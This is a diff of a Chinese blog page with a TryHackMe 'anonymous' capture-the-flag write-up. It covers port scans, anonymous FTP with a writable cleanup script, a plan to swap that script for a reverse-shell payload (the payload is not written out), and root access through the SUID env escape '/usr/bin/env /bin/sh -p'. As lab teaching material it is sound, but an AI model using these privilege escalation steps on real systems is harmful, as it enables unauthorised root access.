+<h2 id="rootshell"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#rootshell"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>rootshell</h2>
 <p>env具有suid 权限可以进行提权</p>
-<pre><code>/usr/bin/env /bin/sh -p
-</code></pre>
-<h2 id="知识点回顾">知识点回顾<a class="heading-anchor" aria-label="定位到此小节" href="#知识点回顾">#</a></h2>
-<h3 id="使用find查找所有系统-suid-程序">使用 <code>find</code> 查找所有系统 SUID 程序<a class="heading-anchor" aria-label="定位到此小节" href="#使用find查找所有系统-suid-程序">#</a></h3>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>/usr/bin/env /bin/sh -p</span></span></code></pre>
+<h2 id="知识点回顾"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#知识点回顾"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>知识点回顾</h2>
+<h3 id="使用find查找所有系统-suid-程序"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="###" href="#使用find查找所有系统-suid-程序"><span data-glyph="marker" aria-hidden="true">###</span><span data-glyph="check" aria-hidden="true">✓</span></a>使用 <code>find</code> 查找所有系统 SUID 程序</h3>
 <p>可以更精确地查看系统中常见的目录中具有 SUID 权限的程序，例如：</p>
 <p><code>find /bin /sbin /usr/bin /usr/sbin -type f -perm -4000 2>/dev/null</code></p>
 <p>这些目录通常包含系统的可执行文件，通过此命令你可以检查这些目录中是否存在具有 SUID 权限的文件。</p>
-<h3 id="使用which或whereis确定程序的位置">使用 <code>which</code> 或 <code>whereis</code> 确定程序的位置<a class="heading-anchor" aria-label="定位到此小节" href="#使用which或whereis确定程序的位置">#</a></h3>
+<h3 id="使用which或whereis确定程序的位置"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="###" href="#使用which或whereis确定程序的位置"><span data-glyph="marker" aria-hidden="true">###</span><span data-glyph="check" aria-hidden="true">✓</span></a>使用 <code>which</code> 或 <code>whereis</code> 确定程序的位置</h3>
 <p>如果你怀疑某个程序具有 SUID 权限，可以使用 <code>which</code> 或 <code>whereis</code> 命令来查找该程序的路径，然后使用 <code>ls -l</code> 查看其权限：</p>
 <p><code>which &#x3C;program_name></code></p>
 <p><code>which passwd</code></p>
 <p>然后查看 <code>passwd</code> 程序的权限：</p>
 <p><code>ls -l $(which passwd)</code></p>
-<h3 id="示例输出">示例输出<a class="heading-anchor" aria-label="定位到此小节" href="#示例输出">#</a></h3>
+<h3 id="示例输出"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="###" href="#示例输出"><span data-glyph="marker" aria-hidden="true">###</span><span data-glyph="check" aria-hidden="true">✓</span></a>示例输出</h3>
 <p>如果一个文件具有 SUID 权限，你将看到类似以下的输出：</p>
 <p><code>-rwsr-xr-x 1 root root 12345 Apr 1 2024 /usr/bin/passwd</code></p>
 <p>在这个例子中，<code>/usr/bin/passwd</code> 是一个 SUID 程序，意味着即使普通用户执行它，它也会以 root 权限运行。</p>
-<h3 id="总结">总结<a class="heading-anchor" aria-label="定位到此小节" href="#总结">#</a></h3>
+<h3 id="总结"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="###" href="#总结"><span data-glyph="marker" aria-hidden="true">###</span><span data-glyph="check" aria-hidden="true">✓</span></a>总结</h3>
 <p>通过使用 <code>find</code> 命令查找具有 SUID 权限的程序，或者直接查看文件的权限，你可以识别出可能带来安全风险的程序。确保定期检查系统中具有 SUID 权限的程序，并限制它们的使用权限，尤其是对于不再需要的 SUID 程序。</p>
-<h2 id="总结-1">总结<a class="heading-anchor" aria-label="定位到此小节" href="#总结-1">#</a></h2><!----></article> <!--[0--><div class="mt-12 flex flex-wrap items-center gap-x-3.5 gap-y-1.5 text-[12px] text-ink-2"><!--[--><a href="/tags/%E9%9D%B6%E5%9C%BA/" class="transition-colors hover:text-ink"><span class="text-fade">#</span>靶场</a><a href="/tags/thm/" class="transition-colors hover:text-ink"><span class="text-fade">#</span>THM</a><!--]--></div><!--]--> <nav aria-label="上下篇" class="mt-10 grid gap-6 border-t border-hairline pt-7 sm:grid-cols-2"><!--[0--><a href="/posts/2024/wreath/" class="group space-y-1"><div class="text-[11.5px] text-ink-2">‹ 上一篇</div> <p class="text-[14px] text-ink transition-opacity group-hover:opacity-70">THM-wreath</p></a><!--]--> <!--[0--><a href="/posts/2024/dogcat/" class="group space-y-1 text-left sm:text-right"><div class="text-[11.5px] text-ink-2">下一篇 ›</div> <p class="text-[14px] text-ink transition-opacity group-hover:opacity-70">dogcat</p></a><!--]--></nav> <!--[-1--><!--]--><!----> <!----><!--[0--><aside aria-label="目录" class="fixed top-24 right-8 hidden w-48 opacity-45 transition-opacity duration-200 hover:opacity-100 xl:block"><div class="max-h-[calc(100vh-10rem)] overflow-y-auto"><ul class="space-y-1.5 text-[11.5px] leading-snug"><!--[--><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#题目描述" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">题目描述</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#基本信息" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">基本信息</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#信息搜集" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">信息搜集</a></li><li class="relative pl-3 pl-5"><!--[-1--><!--]--> <a href="#端口扫描" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">端口扫描</a></li><li class="relative pl-3 pl-5"><!--[-1--><!--]--> <a href="#扫描总结" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">扫描总结：</a></li><li class="relative pl-3 pl-5"><!--[-1--><!--]--> <a href="#路径枚举" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">路径枚举</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#漏洞发现" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">漏洞发现</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#漏洞利用" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">漏洞利用</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#webshell" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">webshell</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#usershell" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">usershell</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#rootshell" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">rootshell</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#知识点回顾" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">知识点回顾</a></li><li class="relative pl-3 pl-5"><!--[-1--><!--]--> <a href="#使用find查找所有系统-suid-程序" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">使用 find 查找所有系统 SUID 程序</a></li><li class="relative pl-3 pl-5"><!--[-1--><!--]--> <a href="#使用which或whereis确定程序的位置" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">使用 which 或 whereis 确定程序的位置</a></li><li class="relative pl-3 pl-5"><!--[-1--><!--]--> <a href="#示例输出" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">示例输出</a></li><li class="relative pl-3 pl-5"><!--[-1--><!--]--> <a href="#总结" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">总结</a></li><li class="relative pl-3 "><!--[-1--><!--]--> <a href="#总结-1" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">总结</a></li><!--]--></ul></div></aside><!--]--> <!--[-1--><!--]--><!----></div><!--]--><!----></main> <footer class="mt-20 pb-20"><div class="ia-sheet"><div class="flex flex-wrap items-center justify-between gap-3 text-[11.5px] text-ink-2"><div class="flex flex-wrap items-center gap-x-3 gap-y-1"><a href="https://github.com/0xfelixli" target="_blank" rel="noopener noreferrer" class="transition-colors hover:text-ink">GitHub</a> <span class="text-fade">·</span> <a href="https://x.com/0xfelixli" target="_blank" rel="noopener noreferrer" class="transition-colors hover:text-ink">X</a> <span class="text-fade">·</span> <a href="mailto:0xfelixli@gmail.com" class="transition-colors hover:text-ink">Email</a> <span class="text-fade">·</span> <a href="/rss.xml" target="_blank" rel="noopener noreferrer" class="transition-colors hover:text-ink">RSS</a></div> <span class="text-[11px] text-fade tabular-nums">© 2026 Felix Leo</span></div></div></footer> <div class="fixed right-0 bottom-0 left-0 z-30 border-t border-hairline bg-bar"><div class="ia-sheet flex h-11 items-center justify-between gap-3"><div class="min-w-0 truncate text-[11.5px] text-ink-2 tabular-nums"><!--[-1--><span>Felix Leo</span><!--]--></div> <div class="flex shrink-0 items-center gap-2"><!--[-1--><!--]--> <button type="button" class="ia-key" aria-label="打开检索面板"><span>⌘K</span> <span class="hidden text-[11.5px] font-normal text-ink-2 sm:inline">检索</span></button> <button type="button" class="ia-key" aria-label="切换到深色纸面">深色</button></div></div></div><!----> <!--[-1--><!--]--><!----><!--]--><!--]--> <!--[-1--><!--]--><!--]-->
+<h2 id="总结-1"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#总结-1"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>总结</h2><!----></article> <!--[0--><div class="font-ui mt-14 flex flex-wrap items-center gap-x-4 gap-y-1.5 text-[12.5px] text-ink-2"><!--[--><a href="/tags/%E9%9D%B6%E5%9C%BA/" class="-my-1 py-1 transition-colors hover:text-ink"><span class="font-mono text-fade">#</span>靶场</a><a href="/tags/thm/" class="-my-1 py-1 transition-colors hover:text-ink"><span class="font-mono text-fade">#</span>THM</a><!--]--></div><!--]--> <nav aria-label="上下篇" class="mt-14 grid gap-7 pt-2 sm:grid-cols-2"><!--[0--><a href="/posts/2024/wreath/" class="group space-y-1.5"><div class="font-ui text-[12px] text-ink-2">‹ 上一篇</div> <p class="text-[14.5px] leading-[1.5] text-ink transition-opacity group-hover:opacity-70">THM-wreath</p></a><!--]--> <!--[0--><a href="/posts/2024/dogcat/" class="group space-y-1.5 text-left sm:text-right"><div class="font-ui text-[12px] text-ink-2">下一篇 ›</div> <p class="text-[14.5px] leading-[1.5] text-ink transition-opacity group-hover:opacity-70">dogcat</p></a><!--]--></nav> <!----><!--[-1--><!--]--><!----> <!--[0--><aside aria-label="目录" class="font-ui fixed top-24 right-8 hidden w-52 opacity-80 transition-opacity duration-160 focus-within:opacity-100 hover:opacity-100 xl:block"><div class="ia-scroll-mask max-h-[calc(100vh-10rem)] overflow-y-auto pr-1 pb-5"><ul class="space-y-1.5 text-[12px] leading-[1.45]"><!--[--><li class="relative pl-3"><!--[-1--><!--]--> <a href="#题目描述" data-toc-id="题目描述" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">题目描述</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#基本信息" data-toc-id="基本信息" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">基本信息</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#信息搜集" data-toc-id="信息搜集" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">信息搜集</a></li><li class="relative pl-5"><!--[-1--><!--]--> <a href="#端口扫描" data-toc-id="端口扫描" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">端口扫描</a></li><li class="relative pl-5"><!--[-1--><!--]--> <a href="#扫描总结" data-toc-id="扫描总结" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">扫描总结：</a></li><li class="relative pl-5"><!--[-1--><!--]--> <a href="#路径枚举" data-toc-id="路径枚举" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">路径枚举</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#漏洞发现" data-toc-id="漏洞发现" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">漏洞发现</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#漏洞利用" data-toc-id="漏洞利用" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">漏洞利用</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#webshell" data-toc-id="webshell" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">webshell</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#usershell" data-toc-id="usershell" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">usershell</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#rootshell" data-toc-id="rootshell" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">rootshell</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#知识点回顾" data-toc-id="知识点回顾" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">知识点回顾</a></li><li class="relative pl-5"><!--[-1--><!--]--> <a href="#使用find查找所有系统-suid-程序" data-toc-id="使用find查找所有系统-suid-程序" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">使用 find 查找所有系统 SUID 程序</a></li><li class="relative pl-5"><!--[-1--><!--]--> <a href="#使用which或whereis确定程序的位置" data-toc-id="使用which或whereis确定程序的位置" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">使用 which 或 whereis 确定程序的位置</a></li><li class="relative pl-5"><!--[-1--><!--]--> <a href="#示例输出" data-toc-id="示例输出" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">示例输出</a></li><li class="relative pl-5"><!--[-1--><!--]--> <a href="#总结" data-toc-id="总结" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">总结</a></li><li class="relative pl-3"><!--[-1--><!--]--> <a href="#总结-1" data-toc-id="总结-1" class="block py-0.5 transition-colors text-ink-2 hover:text-ink">总结</a></li><!--]--></ul></div></aside><!--]--> <!--[-1--><!--]--><!----><!----></div><!--]--><!----></main> <footer class="mt-24 pb-[calc(5rem+env(safe-area-inset-bottom))]"><div class="ia-sheet"><div class="font-ui flex flex-wrap items-center justify-between gap-3 text-[12px] leading-[1.5] text-ink-2"><div class="flex flex-wrap items-center gap-x-3 gap-y-1"><a href="https://github.com/0xfelixli" target="_blank" rel="noopener noreferrer" class="py-1 transition-colors hover:text-ink">GitHub</a> <span class="text-fade">·</span> <a href="https://x.com/0xfelixli" target="_blank" rel="noopener noreferrer" class="py-1 transition-colors hover:text-ink">X</a> <span class="text-fade">·</span> <a href="mailto:0xfelixli@gmail.com" class="py-1 transition-colors hover:text-ink">Email</a> <span class="text-fade">·</span> <a href="/rss.xml" target="_blank" rel="noopener noreferrer" class="py-1 transition-colors hover:text-ink">RSS</a> <span class="text-fade">·</span> <a href="/llms.txt" target="_blank" rel="noopener noreferrer" class="py-1 transition-colors hover:text-ink">llms.txt</a></div> <span class="ia-meta text-[11px] text-ink-2">© 2026 Felix Leo</span></div></div></footer> <div class="fixed right-0 bottom-0 left-0 z-30 border-t border-hairline bg-bar pb-[env(safe-area-inset-bottom)]"><div class="relative mx-auto flex h-11 w-full max-w-[728px] items-center justify-between gap-2.5 px-4 sm:pl-14 sm:pr-8"><div class="ia-meta min-w-0 truncate text-[11.5px] leading-[1.45] text-ink-2"><!--[-1--><span>Felix Leo</span><!--]--></div> <div class="flex shrink-0 items-center gap-1.5 sm:gap-2"><!--[-1--><!--]--> <button type="button" aria-expanded="false" aria-haspopup="dialog" aria-label="排版设置" title="排版字体与行距" class="ia-key">Aa</button> <button type="button" class="ia-key" aria-label="打开检索面板"><span class="tracking-[0.04em]">⌘K</span> <span class="font-ui hidden text-[11.5px] font-normal text-ink-2 sm:inline">检索</span></button> <button type="button" class="ia-key" aria-label="切换到深色纸面">深色</button></div> <!--[-1--><!--]--></div></div><!----> <!--[-1--><!--]--><!----><!--]--><!--]--> <!--[-1--><!--]--><!--]-->
 			
 			<script>
 				{
-					__sveltekit_14lltww = {
+					__sveltekit_1ni2dg4 = {
 						base: new URL("../../..", location).pathname.slice(0, -1)
 					};
 
 					const element = document.currentScript.parentElement;
 
 					Promise.all([
-						import("../../../_app/immutable/entry/start.Ct6W1PO4.js"),
-						import("../../../_app/immutable/entry/app.dE6dEsAX.js")
+						import("../../../_app/immutable/entry/start.CgqzXziJ.js"),
+						import("../../../_app/immutable/entry/app.7Oq0N-NS.js")
 					]).then(([kit, app]) => {
 						kit.start(app, element, {
 							node_ids: [0, 8],
-							data: [null,{type:"data",data:{post:{id:"2024/anonymous",year:"2024",slug:"anonymous",segments:["2024","anonymous"],url:"/posts/2024/anonymous/",title:"anonymous",description:"尝试获取两个标志！扎根机器并证明您对基础知识的理解！这是一个面向初学者的虚拟机。获取这两个标志需要一些 Linux 和权限提升方法的基本知识。",author:"felix",pubDatetime:"2024-11-19T16:00:00.000Z",modDatetime:null,tags:["靶场","THM"],featured:false,draft:false,category:"lab",readingMinutes:3,wordCount:889,coverImage:"/assets/img/Pasted%20image%2020241120230510.png",canonicalURL:void 0},html:"\u003Ch2 id=\"题目描述\">题目描述\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#题目描述\">#\u003C/a>\u003C/h2>\n\u003Cblockquote>\n\u003Cp>难度：middle\n描述：\n尝试获取两个标志！扎根机器并证明您对基础知识的理解！这是一个面向初学者的虚拟机。获取这两个标志需要一些 Linux 和权限提升方法的基本知识。\u003C/p>\n\u003C/blockquote>\n\u003Chr>\n\u003Ch2 id=\"基本信息\">基本信息\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#基本信息\">#\u003C/a>\u003C/h2>\n\u003Ctable class=\"article-table\">\n\u003Cthead>\n\u003Ctr>\n\u003Cth>🚀\u003C/th>\n\u003Cth>本地机器信息\u003C/th>\n\u003Cth>目标机器信息\u003C/th>\n\u003C/tr>\n\u003C/thead>\n\u003Ctbody>\n\u003Ctr>\n\u003Ctd>IP\u003C/td>\n\u003Ctd>10.17.5.121\u003C/td>\n\u003Ctd>10.10.226.88\u003C/td>\n\u003C/tr>\n\u003Ctr>\n\u003Ctd>OS\u003C/td>\n\u003Ctd>kali\u003C/td>\n\u003Ctd>linux\u003C/td>\n\u003C/tr>\n\u003C/tbody>\n\u003C/table>\n\u003Ch2 id=\"信息搜集\">信息搜集\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#信息搜集\">#\u003C/a>\u003C/h2>\n\u003Ch3 id=\"端口扫描\">端口扫描\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#端口扫描\">#\u003C/a>\u003C/h3>\n\u003Cpre>\u003Ccode>┌──(leo㉿HACK)-[~]\n└─$ naabu -host 10.10.226.88\n\n                  __\n  ___  ___  ___ _/ /  __ __\n / _ \\/ _ \\/ _ \\/ _ \\/ // /\n/_//_/\\_,_/\\_,_/_.__/\\_,_/\n\n                projectdiscovery.io\n\n[INF] Current naabu version 2.3.1 (outdated)\n[INF] Running CONNECT scan with non root privileges\n10.10.226.88:445\n10.10.226.88:21\n10.10.226.88:139\n10.10.226.88:22\n[INF] Found 4 ports on host 10.10.226.88 (10.10.226.88)\n\n\u003C/code>\u003C/pre>\n\u003Cp>指纹扫描\u003C/p>\n\u003Cpre>\u003Ccode>nmap -sCV -p 21,22,139,445 10.10.226.88 --min-rate 10000\n\nPORT    STATE SERVICE     VERSION\n21/tcp  open  ftp         vsftpd 2.0.8 or later\n| ftp-anon: Anonymous FTP login allowed (FTP code 230)\n|_drwxrwxrwx    2 111      113          4096 Jun 04  2020 scripts [NSE: writeable]\n| ftp-syst:\n|   STAT:\n| FTP server status:\n|      Connected to ::ffff:10.17.5.121\n|      Logged in as ftp\n|      TYPE: ASCII\n|      No session bandwidth limit\n|      Session timeout in seconds is 300\n|      Control connection is plain text\n|      Data connections will be plain text\n|      At session startup, client count was 3\n|      vsFTPd 3.0.3 - secure, fast, stable\n|_End of status\n22/tcp  open  ssh         OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)\n| ssh-hostkey:\n|   2048 8b:ca:21:62:1c:2b:23:fa:6b:c6:1f:a8:13:fe:1c:68 (RSA)\n|   256 95:89:a4:12:e2:e6:ab:90:5d:45:19:ff:41:5f:74:ce (ECDSA)\n|_  256 e1:2a:96:a4:ea:8f:68:8f:cc:74:b8:f0:28:72:70:cd (ED25519)\n139/tcp open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)\n445/tcp open  netbios-ssn Samba smbd 4.7.6-Ubuntu (workgroup: WORKGROUP)\nService Info: Host: ANONYMOUS; OS: Linux; CPE: cpe:/o:linux:linux_kernel\n\nHost script results:\n|_nbstat: NetBIOS name: ANONYMOUS, NetBIOS user: &#x3C;unknown>, NetBIOS MAC: &#x3C;unknown> (unknown)\n| smb-os-discovery:\n|   OS: Windows 6.1 (Samba 4.7.6-Ubuntu)\n|   Computer name: anonymous\n|   NetBIOS computer name: ANONYMOUS\\x00\n|   Domain name: \\x00\n|   FQDN: anonymous\n|_  System time: 2024-11-20T14:30:58+00:00\n| smb-security-mode:\n|   account_used: guest\n|   authentication_level: user\n|   challenge_response: supported\n|_  message_signing: disabled (dangerous, but default)\n| smb2-security-mode:\n|   2.02:\n|_    Message signing enabled but not required\n| smb2-time:\n|   date: 2024-11-20T14:30:58\n|_  start_date: N/A\n\nService detection performed. Please report any incorrect results at https://nmap.org/submit/ .\nNmap done: 1 IP address (1 host up) scanned in 22.17 seconds\n\u003C/code>\u003C/pre>\n\u003Ch3 id=\"扫描总结\">扫描总结：\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#扫描总结\">#\u003C/a>\u003C/h3>\n\u003Col>\n\u003Cli>\u003Cstrong>目标主机\u003C/strong>：\n\u003Cul>\n\u003Cli>IP 地址：\u003Ccode>10.10.226.88\u003C/code>\u003C/li>\n\u003Cli>主机状态：在线，延迟 0.27s\u003C/li>\n\u003Cli>操作系统：Linux，使用 Samba 服务模拟 Windows 信息（版本 Samba 4.7.6）\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003C/ol>\n\u003Chr>\n\u003Col start=\"2\">\n\u003Cli>\u003Cstrong>端口信息\u003C/strong>：\n\u003Cul>\n\u003Cli>\n\u003Cp>\u003Cstrong>21/tcp (FTP)\u003C/strong>：\u003C/p>\n\u003Cul>\n\u003Cli>服务：vsftpd 3.0.3\u003C/li>\n\u003Cli>特性：\n\u003Cul>\n\u003Cli>支持匿名登录（Anonymous FTP）\u003C/li>\n\u003Cli>存在一个可写目录：\u003Ccode>/scripts\u003C/code>\u003C/li>\n\u003Cli>没有会话带宽限制\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003Cli>安全性：匿名登录与可写目录可能存在敏感信息或恶意文件上传的风险。\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003Cli>\n\u003Cp>\u003Cstrong>22/tcp (SSH)\u003C/strong>：\u003C/p>\n\u003Cul>\n\u003Cli>服务：OpenSSH 7.6p1 (Ubuntu)\u003C/li>\n\u003Cli>支持协议：SSH 2.0\u003C/li>\n\u003Cli>Hostkey 类型：RSA、ECDSA、ED25519\u003C/li>\n\u003Cli>安全性：未显示明显漏洞，但可尝试弱口令或暴力破解测试。\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003Cli>\n\u003Cp>\u003Cstrong>139/tcp 和 445/tcp (SMB)\u003C/strong>：\u003C/p>\n\u003Cul>\n\u003Cli>服务：Samba 文件共享服务\u003C/li>\n\u003Cli>版本：Samba 4.7.6-Ubuntu\u003C/li>\n\u003Cli>特性：\n\u003Cul>\n\u003Cli>NetBIOS 名称：\u003Ccode>ANONYMOUS\u003C/code>\u003C/li>\n\u003Cli>工作组：\u003Ccode>WORKGROUP\u003C/code>\u003C/li>\n\u003Cli>认证模式：用户级别认证，但消息签名被禁用（不安全）\u003C/li>\n\u003Cli>系统时间：\u003Ccode>2024-11-20T14:30:58\u003C/code>\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003C/ol>\n\u003Chr>\n\u003Col start=\"3\">\n\u003Cli>\u003Cstrong>潜在风险\u003C/strong>：\n\u003Cul>\n\u003Cli>FTP 匿名登录和可写目录可能被用于上传恶意文件。\u003C/li>\n\u003Cli>SMB 消息签名被禁用，可能受到中间人攻击。\u003C/li>\n\u003Cli>可以进一步枚举 SMB 服务，查看是否存在敏感共享目录。\u003C/li>\n\u003Cli>端口 22 可以尝试基于暴力破解或默认凭据的测试。\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003C/ol>\n\u003Chr>\n\u003Cp>\u003Cstrong>下一步建议\u003C/strong>：\u003C/p>\n\u003Col>\n\u003Cli>\n\u003Cp>\u003Cstrong>针对 FTP\u003C/strong>：\u003C/p>\n\u003Cul>\n\u003Cli>登录匿名 FTP，检查可用文件或上传测试文件验证是否支持写入。\u003C/li>\n\u003Cli>检查 \u003Ccode>/scripts\u003C/code> 目录下是否存在敏感文件。\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003Cli>\n\u003Cp>\u003Cstrong>针对 SMB\u003C/strong>：\u003C/p>\n\u003Cul>\n\u003Cli>使用 \u003Ccode>smbclient\u003C/code> 或其他工具进一步枚举共享资源。\u003C/li>\n\u003Cli>确认是否有未授权访问的目录或敏感数据。\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003Cli>\n\u003Cp>\u003Cstrong>针对 SSH\u003C/strong>：\u003C/p>\n\u003Cul>\n\u003Cli>尝试弱口令暴力破解或利用已知漏洞进行测试。\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003Cli>\n\u003Cp>\u003Cstrong>综合测试\u003C/strong>：\u003C/p>\n\u003Cul>\n\u003Cli>针对 SMB 和 FTP 的未授权访问，重点检查是否泄露敏感信息或配置文件。\u003C/li>\n\u003C/ul>\n\u003C/li>\n\u003C/ol>\n\u003Cpre>\u003Ccode>┌──(leo㉿HACK)-[~]\n└─$ cat clean.sh\n#!/bin/bash\n\ntmp_files=0\necho $tmp_files\nif [ $tmp_files=0 ]\nthen\n        echo \"Running cleanup script:  nothing to delete\" >> /var/ftp/scripts/removed_files.log\nelse\n    for LINE in $tmp_files; do\n        rm -rf /tmp/$LINE &#x26;&#x26; echo \"$(date) | Removed file /tmp/$LINE\" >> /var/ftp/scripts/removed_files.log;done\nfi\n\u003C/code>\u003C/pre>\n\u003Cp>思路：\n上传恶意的clean.sh 替换这个 导致反弹shell\u003C/p>\n\u003Ch3 id=\"路径枚举\">路径枚举\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#路径枚举\">#\u003C/a>\u003C/h3>\n\u003Ch2 id=\"漏洞发现\">漏洞发现\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#漏洞发现\">#\u003C/a>\u003C/h2>\n\u003Ch2 id=\"漏洞利用\">漏洞利用\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#漏洞利用\">#\u003C/a>\u003C/h2>\n\u003Ch2 id=\"webshell\">webshell\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#webshell\">#\u003C/a>\u003C/h2>\n\u003Ch2 id=\"usershell\">usershell\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#usershell\">#\u003C/a>\u003C/h2>\n\u003Cp>\u003Cimg src=\"/assets/img/Pasted%20image%2020241120230510.png\" alt=\"\" loading=\"lazy\" decoding=\"async\">\u003C/p>\n\u003Ch2 id=\"rootshell\">rootshell\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#rootshell\">#\u003C/a>\u003C/h2>\n\u003Cp>env具有suid 权限可以进行提权\u003C/p>\n\u003Cpre>\u003Ccode>/usr/bin/env /bin/sh -p\n\u003C/code>\u003C/pre>\n\u003Ch2 id=\"知识点回顾\">知识点回顾\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#知识点回顾\">#\u003C/a>\u003C/h2>\n\u003Ch3 id=\"使用find查找所有系统-suid-程序\">使用 \u003Ccode>find\u003C/code> 查找所有系统 SUID 程序\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#使用find查找所有系统-suid-程序\">#\u003C/a>\u003C/h3>\n\u003Cp>可以更精确地查看系统中常见的目录中具有 SUID 权限的程序，例如：\u003C/p>\n\u003Cp>\u003Ccode>find /bin /sbin /usr/bin /usr/sbin -type f -perm -4000 2>/dev/null\u003C/code>\u003C/p>\n\u003Cp>这些目录通常包含系统的可执行文件，通过此命令你可以检查这些目录中是否存在具有 SUID 权限的文件。\u003C/p>\n\u003Ch3 id=\"使用which或whereis确定程序的位置\">使用 \u003Ccode>which\u003C/code> 或 \u003Ccode>whereis\u003C/code> 确定程序的位置\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#使用which或whereis确定程序的位置\">#\u003C/a>\u003C/h3>\n\u003Cp>如果你怀疑某个程序具有 SUID 权限，可以使用 \u003Ccode>which\u003C/code> 或 \u003Ccode>whereis\u003C/code> 命令来查找该程序的路径，然后使用 \u003Ccode>ls -l\u003C/code> 查看其权限：\u003C/p>\n\u003Cp>\u003Ccode>which &#x3C;program_name>\u003C/code>\u003C/p>\n\u003Cp>\u003Ccode>which passwd\u003C/code>\u003C/p>\n\u003Cp>然后查看 \u003Ccode>passwd\u003C/code> 程序的权限：\u003C/p>\n\u003Cp>\u003Ccode>ls -l $(which passwd)\u003C/code>\u003C/p>\n\u003Ch3 id=\"示例输出\">示例输出\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" 